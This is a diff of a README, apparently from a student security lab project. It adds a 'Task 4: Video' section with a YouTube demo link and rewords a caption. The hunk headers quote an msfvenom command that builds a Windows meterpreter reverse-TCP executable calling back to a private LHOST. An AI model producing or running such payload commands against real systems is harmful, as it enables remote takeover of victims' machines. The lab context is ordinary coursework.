@@ -391,7 +391,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 *************************************************************************************************************************************************
 
 
-<p align="center"> <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c"> <img src="https://img.youtube.com/vi/6vIU7ojCW2c/maxresdefault.jpg" alt="Watch the project demo on YouTube" width="800" /> </a> </p> <p align="center"> <strong> (May Need to Manually change the video resolution) </strong> </p>
+<p align="center"> <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c"> <img src="https://img.youtube.com/vi/6vIU7ojCW2c/maxresdefault.jpg" alt="Watch the project demo on YouTube" width="800" /> </a> </p> <p align="center"> <strong> (You may need to manually change the video resolution) </strong> </p>
 
 
 
@@ -413,3 +413,20 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 The easiest compression tool to use, for me, was the basic zip tool using the compress-archive command. The command was already preinstalled with Windows and is the most commonly used format, meaning it is very modular and accepted on practically any platform due to its position as the standard format. 
 
 
+<h1> Task 4: Video </h1>
+
+*************************************************************************************************************************************************
+
+
+<p align="center"> <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c"> <img src="https://img.youtube.com/vi/6vIU7ojCW2c/maxresdefault.jpg" alt="Watch the project demo on YouTube" width="800" /> </a> </p> <p align="center"> <strong> (You may need to manually change the video resolution) </strong> </p>
+
+
+
+<div align="center">
+
+[Link to Video](https://www.youtube.com/watch?v=6vIU7ojCW2c)
+
+</div>
+
+
+*************************************************************************************************************************************************
